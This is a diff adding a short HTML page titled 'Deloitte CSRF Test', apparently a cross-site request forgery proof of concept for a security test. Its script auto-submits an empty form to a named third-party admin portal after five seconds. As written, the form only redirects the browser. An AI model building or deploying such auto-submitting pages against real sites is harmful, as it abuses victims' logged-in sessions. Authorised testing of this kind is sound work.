@@ -1,0 +1,39 @@
+  GNU nano 4.8                                                                      /var/www/html/index.html
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Deloitte CSRF Test</title>
+    <style>
+        body {
+            font-family: "Segoe UI", Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            background-color: #f4f4f4;
+            color: #333;
+        }
+        h1 { color: #86bc25; /* Deloitte Green */ }
+        .status { font-style: italic; color: #666; }
+    </style>
+</head>
+<body>
+
+    <h1>Deloitte CSRF Test</h1>
+    <p class="status">Initializing automated security test...</p>
+
+    <form id="csrf-form" action="https://amartfeedback.com.au/admin-portal/" method="GET">
+        </form>
+
+    <script>
+        // Delay submission by 5 second so you can actually see the UI
+        // before the browser redirects to the target site.
+        setTimeout(function() {
+            document.getElementById('csrf-form').submit();
+        }, 5000);
+    </script>
+
+</body>
+</html>
